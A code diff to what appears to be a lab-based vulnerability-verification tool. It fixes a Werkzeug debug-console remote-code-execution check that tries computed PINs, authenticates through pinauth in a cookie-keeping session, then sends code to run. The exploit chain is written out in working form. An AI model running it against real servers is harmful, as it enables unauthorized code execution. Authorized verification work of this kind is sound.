@@ -13634,16 +13634,24 @@ def verify_generic_werkzeug_debug_rce(
                     step(f"{len(_pin_candidates)} PIN candidato(s) generado(s) — probando...")
             for _pin_candidate in _pin_candidates:
                 try:
-                    # Try to unlock with computed PIN (response not used)
-                    _rq.post(
-                        boot.base_url + _console_ep,
-                        data={"pin": _pin_candidate, "__debugger__": "yes"},
+                    # Same real mechanism as the no-PIN path above (GET + query params on the
+                    # page that showed the debugger, not a POST to a fabricated console path),
+                    # except PIN auth (cmd=pinauth) must happen first and its session cookie
+                    # must carry over to the code-execution request -- a plain module-level
+                    # requests.get()/post() call (what this used before) never persists cookies
+                    # between two separate calls, so the exec request would always look
+                    # unauthenticated even with the right PIN. Use a Session for both calls.
+                    _pin_sess = _rq.Session()
+                    _pin_sess.get(
+                        _exc_url,
+                        params={"__debugger__": "yes", "cmd": "pinauth",
+                                "pin": _pin_candidate, "s": _console_secret or ""},
                         timeout=10,
                     )
-                    r_exec2 = _rq.post(
-                        boot.base_url + _console_ep,
-                        data={"cmd": _code_to_exec, "pin": _pin_candidate,
-                              "__debugger__": "yes"},
+                    r_exec2 = _pin_sess.get(
+                        _exc_url,
+                        params={"__debugger__": "yes", "cmd": _code_to_exec,
+                                "frm": "0", "s": _console_secret or ""},
                         timeout=15,
                     )
                     _check2 = lab.exec_in_container("cat /tmp/wz_canary.txt 2>/dev/null")
